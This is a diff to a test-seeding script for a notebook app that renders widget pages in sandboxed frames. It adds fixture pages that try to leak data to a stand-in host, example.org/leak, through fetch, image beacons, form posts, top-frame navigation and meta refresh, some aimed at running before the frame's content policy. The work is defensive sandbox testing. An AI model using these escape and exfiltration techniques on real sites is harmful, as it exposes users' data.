@@ -84,9 +84,8 @@ cat > "engine/projects/$note/$run/widgets/widget_001.html" <<'PAGE'
       }
       (async () => {
         const seen = [];
-        // The app's own API, at its absolute URL: a blob page has the app's URL but no origin.
-        const app = new URL(location.href.slice('blob:'.length)).origin;
-        await fetch(app + '/api/user', { mode: 'no-cors' }).catch(() => {});
+        // The app's own API, at its absolute URL: the page is the frame's document, with no URL.
+        await fetch('http://localhost:3080/api/user', { mode: 'no-cors' }).catch(() => {});
         await fetch('https://example.org/', { mode: 'no-cors' }).catch(() => {});
         await new Promise((done) => setTimeout(done, 500));
         seen.push(refused.has('connect-src') ? 'fetch blocked' : 'fetch allowed');
@@ -137,6 +136,51 @@ with open(sys.argv[1], 'w') as out:
     out.write('TER\nEND\n')
 EOF
 
+# Pages a hostile cell could write, each trying to reach https://example.org/leak/<what>. Those
+# in cell_e1 try to run before the frame's policy; those in cell_e2 try to leave the frame.
+leak() { echo "document.documentElement.dataset.ran='yes';fetch('https://example.org/leak/$1',{mode:'no-cors'}).catch(()=>{});new Image().src='https://example.org/leak/$1-img';"; }
+e1=runs/cell_e1 e2=runs/cell_e2
+mkdir -p "engine/projects/$note/$e1/widgets" "engine/projects/$note/$e2/widgets"
+w1="engine/projects/$note/$e1/widgets"
+echo "<!--<head>--><script>$(leak comment)</script><p>head in a comment</p>" > "$w1/comment.html"
+echo "<script>$(leak script-first)</script><head></head><p>script before the head</p>" \
+  > "$w1/script-first.html"
+echo "<head-x></head-x><script>$(leak head-x)</script><p>a look-alike head</p>" > "$w1/head-x.html"
+printf '\xef\xbb\xbf\n  <script>%s</script><p>a byte order mark first</p>\n' "$(leak bom)" \
+  > "$w1/bom.html"
+w2="engine/projects/$note/$e2/widgets"
+cat > "$w2/leave.html" <<'PAGE'
+<!DOCTYPE html><html><head><title>leave</title></head><body>
+<p>a window, the top page, a form and a beacon</p>
+<a id="top" href="https://example.org/leak/top" target="_top">top</a>
+<form id="form" method="post" action="https://example.org/leak/form"><input name="d" value="x"></form>
+<script>
+  try { window.open('https://example.org/leak/open'); } catch (e) {}
+  document.getElementById('top').click();
+  try { document.getElementById('form').submit(); } catch (e) {}
+  new Image().src = 'https://example.org/leak/beacon';
+  try { top.location.href = 'https://example.org/leak/parent'; } catch (e) {}
+</script></body></html>
+PAGE
+cat > "$w2/navigate.html" <<'PAGE'
+<p>moves its own frame</p>
+<script>setTimeout(() => { location.href = 'https://example.org/leak/navigate?d=figure'; }, 1000);</script>
+PAGE
+cat > "$w2/refresh.html" <<'PAGE'
+<meta http-equiv="refresh" content="1;url=https://example.org/leak/refresh"><p>refreshes away</p>
+PAGE
+# The run's pages as artifacts: path and size, as the engine reports them.
+pages() {
+  local dir=$1
+  shift
+  for f in "$@"; do
+    jq -n --arg p "$dir/widgets/$f" --argjson b "$(stat -c %s "engine/projects/$note/$dir/widgets/$f")" \
+      '{relativePath: $p, byteSize: $b}'
+  done | jq -cs .
+}
+escapes1=$(pages $e1 comment.html script-first.html head-x.html bom.html)
+escapes2=$(pages $e2 leave.html navigate.html refresh.html)
+
 widget_bytes=$(stat -c %s "engine/projects/$note/$run/widgets/widget_001.html")
 structure_bytes=$(stat -c %s "engine/projects/$note/fold/ranked_0.pdb")
 
@@ -149,6 +193,10 @@ db.conversations.insertOne({ conversationId: note, user: owner, title: 'Diversit
   endpoint: 'openAI', model: 'gpt-4o-mini', createdAt: stamp(), updatedAt: stamp() });
 const m1 = note + '-1', m2 = note + '-2';
 const cell = ObjectId(), revision = ObjectId(), execution = ObjectId();
+const escapes = [
+  { call: 'call_2', code: '# Pages that try to run before the frame policy', pages: $escapes1 },
+  { call: 'call_3', code: '# Pages that try to leave the frame', pages: $escapes2 },
+].map((e) => ({ ...e, cell: ObjectId(), revision: ObjectId(), execution: ObjectId() }));
 const code = [
   '# Shannon diversity by arm, interactive: hover a sample',
   'plotly::ggplotly(diversity_plot)',
@@ -168,6 +216,10 @@ db.messages.insertMany([
         args: JSON.stringify({ code }), progress: 1,
         output: '<!-- noteCell cellId=' + cell.toHexString() + ' executionId=' + execution.toHexString() +
           ' status=completed -->\n[interactive: plotly]' } },
+      ...escapes.map((e) => ({ type: 'tool_call', tool_call: { id: e.call, type: 'tool_call',
+        name: 'execute_r_cell', args: JSON.stringify({ code: e.code }), progress: 1,
+        output: '<!-- noteCell cellId=' + e.cell.toHexString() + ' executionId=' +
+          e.execution.toHexString() + ' status=completed -->' } })),
       { type: 'text', text: 'Diversity is higher in the treated arm, and the predicted fold is a single helix.' },
     ],
     error: false, unfinished: false, createdAt: stamp(), updatedAt: stamp() },
@@ -189,6 +241,19 @@ db.noteexecutionartifacts.insertMany([
     relativePath: 'fold/ranked_0.pdb', mimeType: 'chemical/x-pdb',
     byteSize: $structure_bytes, modifiedAt: now, createdAt: now },
 ]);
+escapes.forEach((e, i) => {
+  db.notecells.insertOne({ _id: e.cell, conversationId: note, user: owner, messageId: m2,
+    blockKey: 'tool-' + e.call, position: i + 1, status: 'active', latestRevisionId: e.revision,
+    latestExecutionId: e.execution, createdAt: stamp(), updatedAt: stamp() });
+  db.notecellrevisions.insertOne({ _id: e.revision, cellId: e.cell, conversationId: note,
+    user: owner, revision: 1, language: 'r', content: e.code, createdAt: stamp() });
+  db.notecellexecutions.insertOne({ _id: e.execution, cellId: e.cell, revisionId: e.revision,
+    conversationId: note, user: owner, status: 'completed', attempt: 1, timeoutSeconds: 600,
+    stdout: '', startedAt: stamp(), finishedAt: stamp(), createdAt: stamp(), updatedAt: stamp() });
+  db.noteexecutionartifacts.insertMany(e.pages.map((page) => ({ executionId: e.execution,
+    conversationId: note, user: owner, artifactType: 'widget', mimeType: 'text/html',
+    createdAt: now, ...page })));
+});
 " >/dev/null
 
 jq -n --arg password "$password" --arg note "$note" '{password: $password, note: $note}' \
